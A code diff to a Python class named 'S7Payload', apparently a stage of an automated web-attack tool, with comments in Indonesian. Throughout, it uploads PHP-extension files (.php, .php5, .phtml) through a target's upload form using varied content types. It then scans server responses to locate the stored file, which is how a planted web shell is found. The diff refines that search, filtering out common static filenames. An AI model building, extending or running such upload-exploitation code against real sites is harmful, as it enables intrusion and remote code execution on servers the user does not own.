@@ -21,6 +21,9 @@ class S7Payload(BaseStage):
         action_url = form["action_url"]
         field_name = form["file_fields"][0]
         data_fields = form.get("data_fields", {})
+        
+        # Pindahkan ajax_headers ke atas biar bisa dipakai di file user
+        ajax_headers = {"X-Requested-With": "XMLHttpRequest"}
 
         random_str = "".join(random.choices(string.ascii_lowercase + string.digits, k=6))
         marker_prefix = f"P-{random_str}-"
@@ -63,8 +66,6 @@ class S7Payload(BaseStage):
                 extensions = [".php", ".php5", ".phtml"]
                 ctypes = ["application/octet-stream"]
         
-        ajax_headers = {"X-Requested-With": "XMLHttpRequest"}
-        
         # C-5: Loop bersarang (Ekstensi x Content-Type)
         for ext in extensions:
             for ctype in ctypes:
@@ -93,11 +94,26 @@ class S7Payload(BaseStage):
                     ctx.http_statuses.append(res.status_code) # N-9: Rekam status
                     
                     file_url = None
-                    # (Hapus baris ctx.attempts.append di bawah ini kalau ada)
                     
-                    # N-6: Jika server me-rename, jangan cari nama final_filename, cari file berekstensi PHP!
-                    if ctx.gates.get("G-B"):
-                        match = re.search(r"['\"]?([a-zA-Z0-9_\-/\.]+\.(?:php\d?|phtml|phar|inc))['\"]?", res.text)
+                    # N-6: Pencarian presisi untuk file yang di-rename
+                    if ctx.gates.get("G-B") and ctx.gates.get("stored_name"):
+                        # Ambil ekstensi dari file yang baru saja kita kirim
+                        final_ext = os.path.splitext(final_filename)[1]
+                        
+                        # Cari semua URL dengan ekstensi tersebut di response (Regex sudah dibenerin)
+                        matches = re.findall(r"['\"]?([a-zA-Z0-9_\-/\.]*" + re.escape(final_ext) + r")['\"]?", res.text)
+                        
+                        # Filter buang nama file statis
+                        static_files = ["index", "config", "db", "database", "footer", "header", "login", "logout"]
+                        match = None
+                        for m in matches:
+                            if not any(sf in m.lower() for sf in static_files):
+                                # Trik bikin dummy match object biar kodenya di bawah tetep jalan
+                                class DummyMatch:
+                                    def __init__(self, val): self.val = val
+                                    def group(self, idx): return self.val
+                                match = DummyMatch(m)
+                                break
                     else:
                         match = re.search(r"['\"]?([a-zA-Z0-9_\-/\.]*" + re.escape(final_filename) + r")['\"]?", res.text)
                     
